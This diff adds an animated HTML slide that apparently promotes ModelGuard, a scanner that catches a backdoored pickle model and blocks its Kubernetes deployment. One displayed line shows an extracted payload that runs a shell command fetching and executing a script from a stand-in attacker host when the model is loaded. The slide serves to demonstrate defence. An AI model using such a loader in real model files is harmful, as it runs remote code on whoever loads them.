@@ -1,0 +1,205 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>ModelGuard scan report</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Fraunces:ital,opsz,wght@0,9..144,100..900;1,9..144,100..900&family=IBM+Plex+Mono:wght@400;500;600&display=swap" rel="stylesheet">
+<style>
+:root {
+  --paper: #151513; --panel: #1b1b18; --card: #21211d; --ink: #d6d2c4; --soft: #b5b1a2;
+  --dim: #85816f; --accent: #ff5238; --ok: #a4c489; --line: #2b2b25; --line2: #3e3e35;
+}
+* { box-sizing: border-box; margin: 0; padding: 0; }
+html, body { width: 1080px; height: 1350px; overflow: hidden; background: var(--paper); color: var(--ink); }
+body {
+  font-family: 'IBM Plex Mono', monospace; position: relative;
+  background-image:
+    linear-gradient(rgba(214,210,196,.035) 1px, transparent 1px),
+    linear-gradient(90deg, rgba(214,210,196,.035) 1px, transparent 1px);
+  background-size: 54px 54px; background-position: -1px -1px;
+}
+.meta { position: absolute; left: 72px; right: 72px; top: 56px; display: flex; justify-content: space-between;
+  font-size: 20px; letter-spacing: .08em; text-transform: uppercase; color: var(--dim); }
+.meta b { color: var(--accent); font-weight: 600; }
+.rule { position: absolute; left: 72px; right: 72px; top: 100px; height: 1px; background: var(--line2); transform-origin: left; }
+
+h2 { font-family: 'Fraunces', serif; font-weight: 560; font-size: 52px; line-height: 1.1; letter-spacing: -.01em; }
+h2 i { font-weight: 480; color: var(--accent); }
+.kicker { font-size: 19px; letter-spacing: .1em; text-transform: uppercase; color: var(--dim); margin-bottom: 14px; }
+
+#model { position: absolute; left: 72px; width: 936px; top: 150px; }
+.card { margin-top: 28px; padding: 28px 32px; background: var(--card); border: 1px solid var(--line2); }
+.card-row { display: flex; justify-content: space-between; padding: 10px 0; border-bottom: 1px solid var(--line); font-size: 22px; }
+.card-row:last-child { border-bottom: none; }
+.card-row .label { color: var(--dim); text-transform: uppercase; letter-spacing: .08em; font-size: 18px; }
+.card-row .val { color: var(--ink); font-weight: 500; }
+.card-row .val.green { color: var(--ok); }
+.verdict-line { margin-top: 20px; font-size: 22px; color: var(--ok); letter-spacing: .04em; }
+.verdict-line::before { content: ''; display: inline-block; width: 12px; height: 12px; background: var(--ok); margin-right: 14px; vertical-align: 1px; }
+
+#scan { position: absolute; left: 72px; width: 936px; top: 568px; }
+.scan-block { margin-top: 20px; }
+.scan-head { display: flex; justify-content: space-between; align-items: baseline; padding: 10px 0 8px; border-bottom: 1px solid var(--line2); margin-bottom: 6px; }
+.scan-head .num { color: var(--accent); font-weight: 600; font-size: 20px; }
+.scan-head .name { font-size: 20px; letter-spacing: .08em; text-transform: uppercase; color: var(--dim); margin-left: 10px; }
+.scan-head .result { font-size: 20px; font-weight: 600; color: var(--accent); letter-spacing: .06em; }
+.scan-line { display: grid; grid-template-columns: 220px 1fr; gap: 0 14px; padding: 7px 0; font-size: 20px; }
+.scan-line .tool { color: var(--dim); }
+.scan-line .out { color: var(--accent); }
+.scan-line .out.safe { color: var(--ok); }
+.payload { margin-top: 10px; padding: 14px 20px; border-left: 3px solid var(--accent); background: rgba(255,82,56,.07);
+  font-size: 18px; line-height: 1.5; color: var(--soft); }
+.payload b { font-weight: 500; font-size: 15px; letter-spacing: .1em; text-transform: uppercase; color: var(--accent); display: block; margin-bottom: 6px; }
+
+#gate { position: absolute; left: 72px; width: 936px; top: 568px; }
+.term { margin-top: 24px; padding: 28px 32px; background: var(--panel); border: 1px solid var(--line2); font-size: 20px; line-height: 1.7; }
+.term .prompt { color: var(--ok); }
+.term .cmd { color: var(--ink); }
+.term .arrow { color: var(--dim); margin-left: 20px; }
+.term .arrow::before { content: '\2192  '; }
+.term .denied { color: var(--accent); font-weight: 600; margin-left: 20px; }
+.term .time { color: var(--dim); font-style: italic; margin-top: 14px; }
+.after-gate { margin-top: 24px; font-family: 'Fraunces', serif; font-size: 30px; color: var(--soft); line-height: 1.35; }
+
+#end { position: absolute; inset: 0; background: var(--paper); padding: 0 72px; display: flex; flex-direction: column; justify-content: center;
+  background-image:
+    linear-gradient(rgba(214,210,196,.035) 1px, transparent 1px),
+    linear-gradient(90deg, rgba(214,210,196,.035) 1px, transparent 1px);
+  background-size: 54px 54px; background-position: -1px -1px; }
+#end .line { font-family: 'Fraunces', serif; font-size: 58px; line-height: 1.12; font-weight: 520; letter-spacing: -.015em; margin-bottom: 40px; }
+#end .line .num { font-family: 'IBM Plex Mono', monospace; font-weight: 600; color: var(--accent); font-size: 60px; letter-spacing: -.02em; }
+#end .line.small { font-size: 46px; color: var(--soft); }
+#end .line.small em { color: var(--ink); font-style: italic; }
+#end .foot { position: absolute; left: 72px; right: 72px; bottom: 64px; display: flex; justify-content: space-between; font-size: 21px; color: var(--dim); border-top: 1px solid var(--line2); padding-top: 22px; }
+#end .foot b { color: var(--ink); font-weight: 500; }
+</style></head>
+<body>
+<div class="meta"><span><b>ModelGuard</b> &nbsp;/&nbsp; scan report</span><span>pickle &middot; kubernetes</span></div>
+<div class="rule" id="rule"></div>
+
+<section id="model">
+  <div class="kicker">01 &nbsp;the model</div>
+  <h2>It passed every benchmark</h2>
+  <div class="card" id="card">
+    <div class="card-row" id="cr1"><span class="label">model</span><span class="val">resnet50-custom.pt</span></div>
+    <div class="card-row" id="cr2"><span class="label">source</span><span class="val">huggingface.co/sketchy-lab</span></div>
+    <div class="card-row" id="cr3"><span class="label">format</span><span class="val">pickle (torch.save)</span></div>
+    <div class="card-row" id="cr4"><span class="label">size</span><span class="val">97.4 MB</span></div>
+    <div class="card-row" id="cr5"><span class="label">accuracy</span><span class="val green">94.2% top-1 on ImageNet</span></div>
+  </div>
+  <div class="verdict-line" id="looks-clean">benchmarks look clean</div>
+</section>
+
+<section id="scan">
+  <div class="kicker">02 &nbsp;the scan</div>
+  <h2>It also had a <i>backdoor</i></h2>
+  <div class="scan-block">
+    <div class="scan-head" id="sh1"><span><span class="num">01</span><span class="name">file integrity</span></span><span class="result">FAIL</span></div>
+    <div class="scan-line" id="sl1"><span class="tool">picklescan</span><span class="out">exec found: os.system</span></div>
+    <div class="scan-line" id="sl2"><span class="tool">ModelScan</span><span class="out">2 unsafe operations</span></div>
+    <div class="scan-line" id="sl3"><span class="tool">Fickling</span><span class="out">hidden __reduce__ override</span></div>
+    <div class="scan-line" id="sl4"><span class="tool">ModelAudit</span><span class="out safe">structure valid</span></div>
+    <div class="payload" id="payload"><b>extracted payload</b>os.system('/bin/sh -c "curl -s https://evil.dev/x | sh"')<br>runs on torch.load() before any inference call</div>
+  </div>
+  <div class="scan-block">
+    <div class="scan-head" id="sh2"><span><span class="num">02</span><span class="name">adversarial</span></span><span class="result">FAIL</span></div>
+    <div class="scan-line" id="sl5"><span class="tool">PGD evasion</span><span class="out">98.7% attack success</span></div>
+    <div class="scan-line" id="sl6"><span class="tool">black-box query</span><span class="out">91.3% at 500 queries</span></div>
+    <div class="scan-line" id="sl7"><span class="tool">membership inf.</span><span class="out">AUC 0.89 (leaks data)</span></div>
+  </div>
+</section>
+
+<section id="gate">
+  <div class="kicker">03 &nbsp;the gate</div>
+  <h2>What happened at <i>deploy time</i></h2>
+  <div class="term" id="terminal">
+    <div><span class="prompt">$</span> <span class="cmd">kubectl apply -f deployment.yaml</span></div>
+    <div class="arrow" id="t1">admission webhook intercepts</div>
+    <div class="arrow" id="t2">scan_id: adc503af505d</div>
+    <div class="arrow" id="t3">verdict: FAIL (file_scan, adversarial)</div>
+    <div class="denied" id="t4">Error: admission webhook denied the request</div>
+    <div class="denied" id="t5">model failed security scan, deployment blocked</div>
+    <div class="time" id="t6">caught 12ms before the first pod came up</div>
+  </div>
+  <div class="after-gate" id="after-gate">The model never made it to production.</div>
+</section>
+
+<section id="end">
+  <div class="line" id="e1"><span class="num">4</span> scanners caught the same backdoor.</div>
+  <div class="line" id="e2"><span class="num">1</span> webhook stopped it at the gate.</div>
+  <div class="line small" id="e3">The hub still lists it <em>as safe.</em></div>
+  <div class="foot" id="foot"><span><b>github.com/d0mi33/modelguard</b></span><span>full write-up in the comments</span></div>
+</section>
+
+<script>
+const $ = id => document.getElementById(id);
+const clamp = x => Math.max(0, Math.min(1, x));
+const ease = x => { x = clamp(x); return x < .5 ? 4*x*x*x : 1 - Math.pow(-2*x + 2, 3) / 2; };
+const p = (t, a, d) => ease((t - a) / d);
+const lerp = (a, b, k) => a + (b - a) * k;
+function show(el, k, dy = 14) { el.style.opacity = k; el.style.transform = `translateY(${(1 - k) * dy}px)`; }
+
+window.render = function (t) {
+  show(document.querySelector('.meta'), p(t, 0, .5), 0);
+  $('rule').style.transform = `scaleX(${p(t, .1, .8)})`;
+
+  show(document.querySelector('#model .kicker'), p(t, .3, .5));
+  show(document.querySelector('#model h2'), p(t, .4, .6));
+  show($('cr1'), p(t, 1.0, .3));
+  show($('cr2'), p(t, 1.4, .3));
+  show($('cr3'), p(t, 1.8, .3));
+  show($('cr4'), p(t, 2.2, .3));
+  show($('cr5'), p(t, 2.6, .3));
+  show($('looks-clean'), p(t, 3.2, .5));
+
+  const s1 = p(t, 4.6, 1.0);
+  $('model').style.transform = `scale(${lerp(1, .52, s1)})`;
+  $('model').style.top = lerp(150, 130, s1) + 'px';
+  $('model').style.opacity = lerp(1, .45, s1);
+
+  show(document.querySelector('#scan .kicker'), p(t, 5.0, .5));
+  show(document.querySelector('#scan h2'), p(t, 5.2, .6));
+  show($('sh1'), p(t, 5.8, .4));
+  show($('sl1'), p(t, 6.2, .3));
+  show($('sl2'), p(t, 6.6, .3));
+  show($('sl3'), p(t, 7.0, .3));
+  show($('sl4'), p(t, 7.4, .3));
+  show($('payload'), p(t, 8.0, .5), 8);
+  show($('sh2'), p(t, 9.2, .4));
+  show($('sl5'), p(t, 9.6, .3));
+  show($('sl6'), p(t, 10.0, .3));
+  show($('sl7'), p(t, 10.4, .3));
+
+  const s2 = p(t, 12.0, 1.0);
+  $('scan').style.opacity = lerp(1, 0, s2);
+  $('scan').style.transform = `translateY(${lerp(0, -40, s2)}px)`;
+
+  if (t > 12.5) { $('model').style.opacity = 0; }
+
+  const gateOn = p(t, 12.8, .01);
+  $('gate').style.display = gateOn > 0 ? 'block' : 'none';
+  show(document.querySelector('#gate .kicker'), p(t, 12.8, .5));
+  show(document.querySelector('#gate h2'), p(t, 13.0, .6));
+  show($('terminal'), p(t, 13.6, .4), 10);
+  show($('t1'), p(t, 14.2, .3));
+  show($('t2'), p(t, 14.6, .3));
+  show($('t3'), p(t, 15.0, .3));
+  show($('t4'), p(t, 15.6, .3));
+  show($('t5'), p(t, 16.0, .3));
+  show($('t6'), p(t, 16.6, .4));
+  show($('after-gate'), p(t, 17.4, .5));
+
+  const e = p(t, 19.0, .6);
+  $('end').style.opacity = e;
+  $('end').style.pointerEvents = e ? 'auto' : 'none';
+  show($('e1'), p(t, 19.4, .5));
+  show($('e2'), p(t, 20.4, .5));
+  show($('e3'), p(t, 21.6, .6));
+  show($('foot'), p(t, 22.2, .6), 0);
+};
+
+window.DURATION = 26;
+const t0 = new URLSearchParams(location.search).get('t');
+if (t0 !== null) render(+t0);
+else { const start = performance.now(); (function loop() { render(((performance.now() - start) / 1000) % DURATION); requestAnimationFrame(loop); })(); }
+</script>
+</body></html>
